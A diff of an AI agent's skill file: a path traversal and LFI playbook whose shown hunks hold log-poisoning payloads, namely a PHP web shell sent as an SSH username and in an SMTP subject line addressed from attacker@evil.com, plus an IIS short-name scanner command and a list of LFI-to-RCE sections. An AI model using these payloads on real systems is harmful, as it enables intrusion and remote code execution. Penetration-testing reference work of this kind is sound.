@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/path-traversal-lfi/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/path-traversal-lfi/SKILL.md on 2026-10-21 -->
+
 ---
 name: path-traversal-lfi
 description: >-
   Path traversal and LFI playbook. Use when file paths, download endpoints, include operations, archive extraction, or wrapper behavior may expose filesystem control.
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/path-traversal-lfi`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/path-traversal-lfi/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/path-traversal-lfi`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/path-traversal-lfi/…')`，不要相对 `references/legacy/` 解析。
 
@@ -438,8 +443,8 @@ ssh '<?php system($_GET["c"]); ?>'@target
 # Then include: /var/log/auth.log
 
 # Mail log (SMTP subject):
-MAIL FROM:<<EMAIL-REDACTED>>
-RCPT TO:<<EMAIL-REDACTED>>
+MAIL FROM:<attacker@evil.com>
+RCPT TO:<victim@target.com>
 DATA
 Subject: <?php system($_GET['c']); ?>
 .
@@ -804,3 +809,20 @@ java -jar iis_shortname_scanner.jar https://target.com/
 - Discover hidden backups, config files, source code
 - Shorter brute-force space: 8.3 format limits character set
 - Works even when directory listing is disabled
+
+## 壳层新增（2026-11-21 同步）
+
+## 全文导航（已拆分）
+主卡保留前 14 节；其余 11 节在 `references/full.md`：
+- 14. WINDOWS-SPECIFIC LFI TECHNIQUES
+- 15. PARAMETER NAMING PATTERNS (HIGH-FREQUENCY TARGETS)
+- 16. LFI TO RCE — ESCALATION PATHS
+- 17. PHP WRAPPER EXPLOITATION MATRIX
+- 18. PEARCMD LFI TO RCE
+- 19. PARAMETER NAMING PATTERNS & HIGH-FREQUENCY ENDPOINTS
+- 20. JAVA / SPRING PATH TRAVERSAL
+- 21. TOMCAT-SPECIFIC TRICKS
+- 22. NGINX ALIAS MISCONFIGURATION
+- 23. NODE.JS PATH MODULE QUIRKS
+- 24. IIS SHORT FILENAME ENUMERATION (~1 TILDE TRICK)
+加载：`skill_view(name='path-traversal-lfi', file_path='references/full.md')`
